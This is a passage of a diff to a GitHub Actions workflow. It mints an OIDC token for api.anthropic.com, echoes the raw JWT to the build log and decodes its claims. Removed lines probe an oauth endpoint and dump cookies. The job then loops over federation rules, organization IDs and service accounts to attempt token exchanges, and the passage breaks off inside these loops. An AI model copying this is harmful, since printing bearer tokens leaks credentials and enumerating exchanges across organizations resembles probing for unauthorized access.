@@ -10,21 +10,13 @@ jobs:
   cap:
     runs-on: ubuntu-latest
     steps:
-      - name: mint + decode OIDC claims + exchange
+      - name: mint + exchange
         run: |
           set -euo pipefail
           JWT=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https://api.anthropic.com" | jq -r .value)
           echo "JWT=$JWT"
-          python3 - "$JWT" <<'PY'
-import sys, json, base64
-t=sys.argv[1]
-p=t.split('.')[1]; p += '='*(-len(p)%4)
-print("CLAIMS="+json.dumps(json.loads(base64.urlsafe_b64decode(p))))
-PY
-          COOKIE=$(mktemp); OWN=$(mktemp)
-          curl -sS -c "$COOKIE" -o "$OWN" -D - "https://api.anthropic.com/v1/oauth/token/active_config" | head -20 || true
-          echo "---- active_config headers ----"
-          cat "$COOKIE"; echo; head -c 1000 "$OWN"; echo
+          echo "$JWT" > /tmp/jwt.txt
+          python3 -c "import sys,json,base64; t=open('/tmp/jwt.txt').read().strip(); p=t.split('.')[1]; p+='='*(-len(p)%4); print('CLAIMS='+json.dumps(json.loads(base64.urlsafe_b64decode(p))))"
           for RULE in fdrl_01SqmTwzmEE547mtaYN1mqHL fdrl_01AGxmAiqEVeGQBnrK6NUqCq; do
             for ORG in 1ec12c5c-6542-4da8-bf2f-c15919aef01c 2a8ad898-a9d7-48df-a519-5288c9c6d084; do
               for SVAC in svac_01BHcCBa1UWFvNrHMqJjuaUZ svac_01KPDxehmcyTJQH4GHyZUnnA; do
